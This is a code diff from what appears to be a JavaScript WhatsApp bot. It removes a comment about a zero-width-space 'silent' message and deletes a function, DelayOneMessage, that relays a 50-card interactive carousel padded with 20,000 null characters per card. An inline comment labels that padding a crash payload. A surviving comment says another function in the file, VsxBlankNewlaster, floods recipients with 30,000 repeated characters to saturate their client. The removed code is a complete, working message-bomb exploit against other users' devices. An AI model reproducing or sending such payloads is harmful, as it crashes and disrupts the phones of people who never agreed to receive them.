@@ -253,23 +253,6 @@ async function VsxBlankNewlaster(rich, target) {
  }
 }
 
-/*
- * Envoi « invisible » : même forme que VsxBlankNewlaster (message construit
- * avec generateWAMessageFromContent puis relayMessage), mais à l'exact
- * opposé en poids.
- *
- * VsxBlankNewlaster répète 30 000 fois un caractère pour saturer le client du
- * destinataire. Ici on envoie une poignée d'espaces de largeur nulle
- * (U+200B, U+2060, U+FEFF) : le message part sans erreur, ne pèse que
- * quelques octets et ne fait planter personne.
- *
- * Honnêteté sur le résultat : WhatsApp affiche quand même une bulle, avec
- * l'heure et les accusés de réception, simplement sans texte visible. Il n'y
- * a pas de message totalement invisible côté destinataire, et ce code ne
- * cherche pas à contourner ça.
- *
- * Retour : { ok: true, id, bytes } en cas de succès, sinon { ok: false, error }.
- */
 const INVISIBLE_CHARS = ["\u200B", "\u2060", "\uFEFF"];
 const SILENT_REPEATS = 4;    
 const SILENT_MAX_BYTES = 64; 
@@ -330,107 +313,6 @@ async function VsxSilentMessage(rich, target, options = {}) {
   }
 }
 
-  async function DelayOneMessage(target, rich) {
-  try {
-    // 1. Récupération de l'image
-    const imageBuffer = (await axios.get("https://files.catbox.moe/kqz0v9.jpg", {
-      responseType: "arraybuffer"
-    })).data;
-
-    // 2. Préparation de l'image via rich.waUploadToServer
-    const media = await prepareWAMessageMedia(
-      { image: imageBuffer },
-      { upload: rich.waUploadToServer }
-    );
-
-    const header = {
-      imageMessage: media.imageMessage,
-      hasMediaAttachment: false,
-      contextInfo: {
-        forwardingScore: 666,
-        isForwarded: true,
-        stanzaId: "./rikz.pdf-" + Date.now(),
-        participant: "0@s.whatsapp.net",
-        remoteJid: "status@broadcast",
-        quotedMessage: {
-          extendedTextMessage: {
-            text: "cuma bisa melihat dia sama yang laen🤧",
-            contextInfo: {
-              mentionedJid: ["13135550002@s.whatsapp.net"],
-              externalAdReply: {
-                title: "RikzzZhiro",
-                body: "./Rikzz.pdf",
-                thumbnailUrl: "",
-                mediaType: 1,
-                sourceUrl: "https://RikzzZhiro.my.id",
-                showAdAttribution: false
-              }
-            }
-          }
-        }
-      }
-    };
-
-    const cards = [];
-    for (let r = 0; r < 50; r++) {
-      cards.push({
-        header,
-        nativeFlowMessage: {
-          name: "cta_copy",
-          messageParamsJson: "\u0000".repeat(20000) // La charge null (crash)
-        }
-      });
-    }
-
-    const msg = generateWAMessageFromContent(
-      target,
-      {
-        viewOnceMessage: {
-          message: {
-            interactiveMessage: {
-              body: { text: " X-FLOW CRASHED " },
-              carouselMessage: {
-                cards,
-                messageVersion: 1
-              },
-              contextInfo: {
-                businessMessageForwardInfo: {
-                  businessOwnerJid: "13135550002@s.whatsapp.net"
-                },
-                stanzaId: "RikzzZhiro" + "-Id" + Math.floor(Math.random() * 99999),
-                forwardingScore: 100,
-                isForwarded: true,
-                mentionedJid: ["13135550002@s.whatsapp.net"],
-                externalAdReply: {
-                  title: "ayah mau iphone",
-                  body: "RikzzZhiro",
-                  thumbnailUrl: "https://RikzzZhiro.com/",
-                  mediaType: 1,
-                  mediaUrl: "",
-                  sourceUrl: null,
-                  showAdAttribution: false
-                }
-              }
-            }
-          }
-        }
-      },
-      {}
-    );
-
-    // ICI : on utilise rich au lieu de sock
-    await rich.relayMessage(target, msg.message, {
-      participant: { jid: target },
-      messageId: msg.key.id
-    });
-    
-    console.log("✅ Sukses Send Delay Icibos🚯");
-    return true;
-  } catch (err) {
-    console.error("❌ DelayOneMessage Error:", err);
-    return { ok: false, error: String(err) };
-  }
-  }
   
 //============
 async function sendImage(imageUrl, caption) {
